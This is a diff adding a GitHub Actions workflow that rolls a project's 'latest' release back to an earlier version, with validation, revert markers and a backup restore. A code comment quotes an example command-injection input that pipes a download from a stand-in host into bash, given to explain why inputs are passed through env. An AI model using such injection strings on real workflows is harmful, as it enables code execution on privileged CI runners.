@@ -1,0 +1,476 @@
+name: Revert Prod
+
+on:
+  workflow_dispatch:
+    inputs:
+      version:
+        description: 'Version tag to revert to (e.g., v0.1.0). Leave empty for the newest earlier release no revert has ruled out.'
+        required: false
+        type: string
+      reason:
+        description: 'Reason for revert'
+        required: true
+        type: string
+
+# Read-only by default, matching the other release workflows; the one job
+# that rewrites the `latest` release elevates itself.
+permissions:
+  contents: read
+
+# A revert started while another is running must wait for it: both rewrite
+# the same release and tag.
+concurrency:
+  group: prod-revert
+  cancel-in-progress: false
+
+# A revert does two things: it moves the rolling `latest` release back to an
+# earlier versioned release, and it records that the build it moved away from
+# was reverted, so the next prod.yml run does not simply deploy it again.
+#
+# The record is an annotated tag, `reverted-<tag>`, on the reverted-away
+# commit (see .github/scripts/stable-channel.sh), plus a REVERTED file next to
+# the archives in the new `latest`. prod.yml refuses to deploy a build whose
+# commit or version a marker names until the version is bumped, or until a
+# run is dispatched with `force_redeploy_reverted`.
+#
+# GitHub cannot swap a release's assets atomically, so the order is what keeps
+# `latest` from being left missing. Every input is checked and the new
+# release is staged as a draft before anything users see changes; the swap
+# itself is three API calls, and a failure in the middle of it puts the
+# backed-up release back.
+jobs:
+  revert:
+    name: Revert Prod
+    runs-on: ubuntu-latest
+    timeout-minutes: 20
+    permissions:
+      contents: write
+    environment: production  # The same approval as a prod deploy, once reviewers exist
+    # prod.yml's deploy job rewrites `latest` too. Each workflow's own group
+    # keeps it to one run at a time; this keeps a revert and a deploy apart.
+    concurrency:
+      group: stable-channel
+      cancel-in-progress: false
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7
+        with:
+          # Every commit and tag: release commits and revert markers are read
+          # from the local tags.
+          fetch-depth: 0
+
+      # Everything needed to put `latest` back exactly as it is, should the
+      # swap fail halfway: its assets, title and notes.
+      - name: Back up the current latest
+        id: current
+        env:
+          GH_TOKEN: ${{ github.token }}
+        run: |
+          set -euo pipefail
+          . .github/scripts/stable-channel.sh
+
+          backup="$RUNNER_TEMP/previous-latest"
+          mkdir -p "$backup"
+          if ! gh release view latest --json tagName >/dev/null 2>&1; then
+            echo "::warning::There is no latest release. This run can only restore one, from an explicit version."
+            echo "exists=false" >> "$GITHUB_OUTPUT"
+            exit 0
+          fi
+          # A latest with no assets is broken already, and must not block the
+          # revert that replaces it; any other download failure stops here.
+          if [ "$(gh release view latest --json assets --jq '.assets | length')" -gt 0 ]; then
+            gh release download latest --dir "$backup"
+          else
+            echo "::warning::latest has no assets to back up."
+          fi
+          gh release view latest --json name --jq '.name // ""' > "$RUNNER_TEMP/previous-latest.title"
+          gh release view latest --json body --jq '.body // ""' > "$RUNNER_TEMP/previous-latest.md"
+          ls -la "$backup"
+
+          # The build `latest` carries, by the COMMIT_SHA asset prod.yml reads.
+          # A release asset is writable by anyone who can write a release, so
+          # its shape is pinned before it reaches git or gh.
+          if [ -f "$backup/COMMIT_SHA" ]; then
+            sha=$(cat "$backup/COMMIT_SHA")
+          else
+            sha=$(tag_commit latest)
+          fi
+          if ! printf '%s' "$sha" | grep -Eq '^[0-9a-f]{40}$' || ! git cat-file -e "$sha^{commit}" 2>/dev/null; then
+            echo "::error::latest names no commit this repository has ('$sha')."
+            exit 1
+          fi
+
+          # Its release tag names the marker. `latest` always sits on a
+          # versioned release's commit when prod.yml or this workflow made
+          # it; failing that, the version at the commit stands in.
+          tag=$(release_tag_at "$sha")
+          if [ -n "$tag" ]; then
+            version=$(tag_version "$tag")
+          else
+            version=$(git show "$sha:Cargo.toml" | python3 -I .github/scripts/workspace-version.py || true)
+            tag="v$version"
+          fi
+          if ! [[ $tag =~ $STABLE_TAG_RE ]]; then
+            echo "::error::Cannot tell which release latest carries (commit $sha, version '$version')."
+            exit 1
+          fi
+
+          {
+            echo "exists=true"
+            echo "sha=$sha"
+            echo "tag=$tag"
+            echo "version=$version"
+          } >> "$GITHUB_OUTPUT"
+          echo "latest carries $tag ($sha)."
+
+      - name: Determine revert target
+        id: target
+        env:
+          GH_TOKEN: ${{ github.token }}
+          # Via `env`, never interpolated into the script body. `${{ }}` is
+          # expanded by the Actions templater before bash sees the line, so a
+          # dispatch input like `x"; curl evil.sh | bash; #` would execute on a
+          # runner holding `contents: write`. Quoting "$INPUT_VERSION" instead
+          # means bash treats it as data.
+          INPUT_VERSION: ${{ inputs.version }}
+          CURRENT_EXISTS: ${{ steps.current.outputs.exists }}
+          CURRENT_SHA: ${{ steps.current.outputs.sha }}
+          CURRENT_TAG: ${{ steps.current.outputs.tag }}
+          CURRENT_VERSION: ${{ steps.current.outputs.version }}
+        run: |
+          set -euo pipefail
+          . .github/scripts/stable-channel.sh
+
+          if [ -n "$INPUT_VERSION" ]; then
+            # Validate the shape before it reaches git or gh: a tag name is
+            # `vX.Y.Z`, optionally with the `+YYYYMMDD` suffix prod adds on a
+            # same-version rebuild.
+            if ! [[ $INPUT_VERSION =~ $STABLE_TAG_RE ]]; then
+              echo "::error::'$INPUT_VERSION' is not a valid version tag (expected vX.Y.Z)."
+              exit 1
+            fi
+            target=$INPUT_VERSION
+            listing=$(stable_release_tags)
+            if ! grep -Fxq -- "$target" <<<"$listing"; then
+              echo "::error::$target is not a published stable release."
+              exit 1
+            fi
+            sha=$(tag_commit "$target")
+            if [ -z "$sha" ]; then
+              echo "::error::Tag '$target' does not exist."
+              exit 1
+            fi
+            version=$(tag_version "$target")
+            if [ "$CURRENT_EXISTS" = "true" ]; then
+              if [ "$sha" = "$CURRENT_SHA" ]; then
+                echo "::error::latest already carries $target ($sha)."
+                exit 1
+              fi
+              # The marker this run leaves rules out the whole version, so
+              # landing on another build of it would leave latest on a
+              # reverted build.
+              if [ "$version" = "$CURRENT_VERSION" ]; then
+                echo "::error::$target is version $version, the version being reverted. Pick a release of another version."
+                exit 1
+              fi
+            fi
+            markers=$(reverted_markers "$sha" "$version")
+            if [ -n "$markers" ]; then
+              echo "::error::$target was itself reverted ($(printf '%s' "$markers" | tr '\n' ' ')). If it is good after all, delete its marker first: gh api -X DELETE repos/$GITHUB_REPOSITORY/git/refs/tags/<marker>"
+              exit 1
+            fi
+            echo "Reverting to the requested release: $target"
+          else
+            if [ "$CURRENT_EXISTS" != "true" ]; then
+              echo "::error::There is no latest release to revert from. Name the release to restore: gh workflow run revert.yml -f version=vX.Y.Z -f reason=..."
+              exit 1
+            fi
+            # The newest release older than the one latest carries, of
+            # another version, on another commit, that no earlier revert
+            # ruled out. Run twice, this steps back twice rather than landing
+            # on the same release again.
+            found=$(newest_unreverted_release "$CURRENT_TAG" "$CURRENT_SHA")
+            if [ -z "$found" ]; then
+              echo "::error::No release older than $CURRENT_TAG that a revert has not already ruled out."
+              exit 1
+            fi
+            target=${found%% *}
+            sha=${found#* }
+            version=$(tag_version "$target")
+            echo "Reverting to the previous release: $target"
+          fi
+
+          {
+            echo "tag=$target"
+            echo "sha=$sha"
+            echo "version=$version"
+          } >> "$GITHUB_OUTPUT"
+
+      - name: Download and verify the target's archives
+        env:
+          GH_TOKEN: ${{ github.token }}
+          TARGET_TAG: ${{ steps.target.outputs.tag }}
+          TARGET_SHA: ${{ steps.target.outputs.sha }}
+        run: |
+          set -euo pipefail
+          mkdir -p release/
+          gh release download "$TARGET_TAG" --dir release/
+          ls -la release/
+
+          # Verify the checksums that ship alongside the binaries before they
+          # are republished as `latest`. Without this the file travels as
+          # decoration: a tampered asset would be promoted with its stale
+          # checksum next to it.
+          bash .github/scripts/verify-release-assets.sh release
+
+          # prod.yml learns what latest carries from its COMMIT_SHA, so the
+          # new latest needs one, and it must name the commit the tag does.
+          if [ -f release/COMMIT_SHA ]; then
+            recorded=$(cat release/COMMIT_SHA)
+            if [ "$recorded" != "$TARGET_SHA" ]; then
+              echo "::error::$TARGET_TAG's COMMIT_SHA ($recorded) is not the commit its tag names ($TARGET_SHA)."
+              exit 1
+            fi
+          else
+            printf '%s\n' "$TARGET_SHA" > release/COMMIT_SHA
+          fi
+
+      - name: Write the revert record
+        env:
+          REASON: ${{ inputs.reason }}
+          CURRENT_EXISTS: ${{ steps.current.outputs.exists }}
+          CURRENT_SHA: ${{ steps.current.outputs.sha }}
+          CURRENT_TAG: ${{ steps.current.outputs.tag }}
+          CURRENT_VERSION: ${{ steps.current.outputs.version }}
+          TARGET_TAG: ${{ steps.target.outputs.tag }}
+          TARGET_SHA: ${{ steps.target.outputs.sha }}
+        run: |
+          set -euo pipefail
+          run_url="$GITHUB_SERVER_URL/$GITHUB_REPOSITORY/actions/runs/$GITHUB_RUN_ID"
+          notes="$RUNNER_TEMP/notes.md"
+
+          if [ "$CURRENT_EXISTS" != "true" ]; then
+            {
+              echo "**RESTORED** to $TARGET_TAG"
+              echo
+              echo "Reason: $REASON"
+              echo
+              echo "Source commit: $TARGET_SHA"
+              echo
+              echo "There was no latest release; this run published one."
+            } > "$notes"
+            exit 0
+          fi
+
+          # Key=value lines next to the archives, so a script or a person can
+          # read what latest moved away from without parsing release notes.
+          # The reason is free text, so it is kept to one line.
+          {
+            echo "reverted_tag=$CURRENT_TAG"
+            echo "reverted_version=$CURRENT_VERSION"
+            echo "reverted_sha=$CURRENT_SHA"
+            echo "restored_tag=$TARGET_TAG"
+            echo "restored_sha=$TARGET_SHA"
+            echo "marker=reverted-$CURRENT_TAG"
+            echo "date=$(date -u +%Y-%m-%dT%H:%M:%SZ)"
+            echo "run=$run_url"
+            printf 'reason=%s\n' "$(printf '%s' "$REASON" | tr '\r\n' '  ')"
+          } > release/REVERTED
+          cat release/REVERTED
+
+          {
+            echo "Reverted $CURRENT_TAG ($CURRENT_SHA)"
+            echo
+            echo "latest moved back to $TARGET_TAG ($TARGET_SHA)."
+            echo "Reason: $REASON"
+            echo "Run: $run_url"
+            echo
+            echo "prod.yml will not deploy version $CURRENT_VERSION, or this commit,"
+            echo "while this tag exists. Bump the version, or dispatch prod.yml with"
+            echo "force_redeploy_reverted=true, which deletes this tag once it deploys."
+          } > "$RUNNER_TEMP/marker.txt"
+
+          {
+            echo "**REVERTED** to $TARGET_TAG"
+            echo
+            echo "Reason: $REASON"
+            echo
+            echo "Source commit: $TARGET_SHA"
+            echo "Reverted from: $CURRENT_TAG ($CURRENT_SHA), now tagged \`reverted-$CURRENT_TAG\`"
+            echo
+            echo "This is a rollback. The previous prod release had issues, and prod.yml"
+            echo "will not deploy version $CURRENT_VERSION again until the version is"
+            echo "bumped. The REVERTED file records the details."
+          } > "$notes"
+
+      # Until the swap, `latest` is untouched, and a failure removes what this
+      # run added (the marker and the staged draft). The swap moves the
+      # `latest` tag before anything else because that is the call most
+      # likely to be refused: it points a ref at an older commit whose
+      # .github/workflows can differ from main's, which needs RELEASE_TOKEN
+      # (see beta.yml). Refused there, the old release is still whole. A
+      # failure after it restores the backup.
+      - name: Swap latest to the target
+        env:
+          GH_TOKEN: ${{ secrets.RELEASE_TOKEN || github.token }}
+          CURRENT_EXISTS: ${{ steps.current.outputs.exists }}
+          CURRENT_SHA: ${{ steps.current.outputs.sha }}
+          CURRENT_TAG: ${{ steps.current.outputs.tag }}
+          TARGET_TAG: ${{ steps.target.outputs.tag }}
+          TARGET_SHA: ${{ steps.target.outputs.sha }}
+        run: |
+          set -euo pipefail
+          repo="repos/$GITHUB_REPOSITORY"
+          marker="reverted-$CURRENT_TAG"
+          staging="revert-staging-$GITHUB_RUN_ID-$GITHUB_RUN_ATTEMPT"
+          token_hint="If GitHub refused for want of the workflows permission, add the RELEASE_TOKEN secret (see CONTRIBUTING.md)."
+          marker_created=false
+          tag_changed=false
+          old_tag=""
+          draft_id=""
+
+          # A release's assets as sorted `<name> <size>` lines, to compare
+          # with what release/ holds.
+          assets_of() {
+            gh api "$repo/$1" --jq '.assets[] | select(.state == "uploaded") | "\(.name) \(.size)"' | sort
+          }
+          want=$(cd release && for f in *; do printf '%s %s\n' "$f" "$(wc -c <"$f" | tr -d ' ')"; done | sort)
+
+          # Before the swap: drop this run's additions and stop.
+          abort() {
+            echo "::error::$1"
+            if [ -n "$draft_id" ]; then
+              gh api -X DELETE "$repo/releases/$draft_id" >/dev/null || echo "::warning::Could not delete the staging draft release $draft_id."
+            fi
+            if [ "$marker_created" = "true" ]; then
+              gh api -X DELETE "$repo/git/refs/tags/$marker" >/dev/null || echo "::warning::Could not delete $marker."
+            fi
+            echo "latest is unchanged."
+            exit 1
+          }
+
+          # During the swap: put the tag and the release back as the backup
+          # step found them, then drop this run's additions. Every command
+          # here runs even if an earlier one fails (errexit is off inside a
+          # function called after `||`), and a failure says what is left.
+          undo() {
+            echo "::error::$1"
+            local restored=true
+            local -a backup
+            if [ "$tag_changed" = "true" ]; then
+              if [ -n "$old_tag" ]; then
+                gh api -X PATCH "$repo/git/refs/tags/latest" -f sha="$old_tag" -F force=true >/dev/null || restored=false
+              else
+                gh api -X DELETE "$repo/git/refs/tags/latest" >/dev/null || restored=false
+              fi
+            fi
+            if [ "$CURRENT_EXISTS" = "true" ] && ! gh api "$repo/releases/tags/latest" >/dev/null 2>&1; then
+              shopt -s nullglob
+              backup=("$RUNNER_TEMP"/previous-latest/*)
+              gh release create latest --verify-tag --latest=false \
+                --title "$(cat "$RUNNER_TEMP/previous-latest.title")" \
+                --notes-file "$RUNNER_TEMP/previous-latest.md" \
+                "${backup[@]}" || restored=false
+            fi
+            if [ "$restored" != "true" ]; then
+              echo "::error::Restoring latest failed. The draft release $draft_id holds $TARGET_TAG's verified archives; publish it by hand with: gh api -X PATCH $repo/releases/$draft_id -f tag_name=latest -F draft=false. The previous latest's archives are the $CURRENT_TAG release's."
+              exit 1
+            fi
+            abort "latest was restored from the backup."
+          }
+
+          # The marker first: if it cannot be written, nothing else is
+          # attempted. A rerun after a failed attempt finds it already there.
+          if [ "$CURRENT_EXISTS" = "true" ]; then
+            existing=$(gh api "$repo/git/ref/tags/$marker" --jq '.object.type + " " + .object.sha' 2>/dev/null || true)
+            if [ -n "$existing" ]; then
+              marked=${existing#* }
+              if [ "${existing%% *}" = "tag" ]; then
+                marked=$(gh api "$repo/git/tags/$marked" --jq .object.sha)
+              fi
+              if [ "$marked" != "$CURRENT_SHA" ]; then
+                abort "$marker already exists, on $marked rather than $CURRENT_SHA."
+              fi
+              echo "$marker already marks $CURRENT_SHA."
+            else
+              tag_object=$(gh api "$repo/git/tags" -f tag="$marker" -F message=@"$RUNNER_TEMP/marker.txt" \
+                -f object="$CURRENT_SHA" -f type=commit --jq .sha) || abort "Could not create the $marker tag object."
+              gh api "$repo/git/refs" -f ref="refs/tags/$marker" -f sha="$tag_object" >/dev/null ||
+                abort "Could not create $marker on $CURRENT_SHA. $token_hint"
+              marker_created=true
+              echo "Marked $CURRENT_SHA as $marker."
+            fi
+          fi
+
+          # Stage the new latest as a draft under a throwaway name. A draft
+          # creates no tag, and nobody sees it.
+          create_ok=true
+          gh release create "$staging" --draft --target "$TARGET_SHA" \
+            --title "PolyWright $TARGET_TAG (reverted)" \
+            --notes-file "$RUNNER_TEMP/notes.md" \
+            release/* || create_ok=false
+          draft_id=$(gh api --paginate "$repo/releases?per_page=100" \
+            --jq ".[] | select(.draft and .tag_name == \"$staging\") | .id" || true)
+          if [ "$create_ok" != "true" ] || [ -z "$draft_id" ]; then
+            abort "Could not stage the new latest as a draft release."
+          fi
+          if [ "$(assets_of "releases/$draft_id")" != "$want" ]; then
+            abort "The staged draft's assets do not match the verified archives."
+          fi
+
+          # The release must still be as the backup step found it.
+          if [ "$CURRENT_EXISTS" = "true" ]; then
+            gh api "$repo/releases/tags/latest" >/dev/null || abort "latest disappeared after it was backed up. Re-run this workflow."
+          elif gh api "$repo/releases/tags/latest" >/dev/null 2>&1; then
+            abort "A latest release appeared after this run looked for one. Re-run this workflow."
+          fi
+
+          # The swap. `old_tag` is what the tag pointed at, for `undo`.
+          old_tag=$(gh api "$repo/git/ref/tags/latest" --jq .object.sha 2>/dev/null || true)
+          if [ -n "$old_tag" ]; then
+            gh api -X PATCH "$repo/git/refs/tags/latest" -f sha="$TARGET_SHA" -F force=true >/dev/null ||
+              abort "Could not move the latest tag to $TARGET_SHA. $token_hint"
+          else
+            gh api "$repo/git/refs" -f ref=refs/tags/latest -f sha="$TARGET_SHA" >/dev/null ||
+              abort "Could not create the latest tag on $TARGET_SHA. $token_hint"
+          fi
+          tag_changed=true
+          if [ "$CURRENT_EXISTS" = "true" ]; then
+            # Without --cleanup-tag: the tag already names the target, and
+            # the draft is published onto it next.
+            gh release delete latest --yes || undo "Could not delete the previous latest release."
+          fi
+          gh api -X PATCH "$repo/releases/$draft_id" -f tag_name=latest -f target_commitish="$TARGET_SHA" \
+            -F draft=false -f make_latest=false >/dev/null ||
+            undo "Could not publish the staged release as latest."
+
+          # Published. From here a failure is reported, not undone: the
+          # new latest is live, and a second swap would be riskier than a
+          # rerun.
+          tag_sha=$(gh api "$repo/git/ref/tags/latest" --jq .object.sha)
+          have=$(assets_of "releases/tags/latest")
+          if [ "$tag_sha" != "$TARGET_SHA" ] || [ "$have" != "$want" ]; then
+            echo "::error::latest was published but does not check out: its tag is on $tag_sha and it carries:"
+            printf '%s\n' "$have"
+            exit 1
+          fi
+
+          {
+            echo "### Reverted latest to $TARGET_TAG"
+            echo
+            echo "- Now: $TARGET_TAG ($TARGET_SHA)"
+            if [ "$CURRENT_EXISTS" = "true" ]; then
+              echo "- Was: $CURRENT_TAG ($CURRENT_SHA), marked \`$marker\`"
+              echo "- prod.yml will not redeploy it until the version is bumped, or a run passes force_redeploy_reverted=true."
+            fi
+          } >> "$GITHUB_STEP_SUMMARY"
+
+      # GitHub's own "Latest release" badge, and the /releases/latest page,
+      # would otherwise keep naming the reverted version. prod.yml gives the
+      # badge to each versioned release, so the revert hands it back to one.
+      - name: Mark the target as GitHub's latest release
+        env:
+          GH_TOKEN: ${{ github.token }}
+          TARGET_TAG: ${{ steps.target.outputs.tag }}
+        run: |
+          gh release edit "$TARGET_TAG" --latest ||
+            echo "::warning::Could not mark $TARGET_TAG as GitHub's latest release; do it from the releases page."
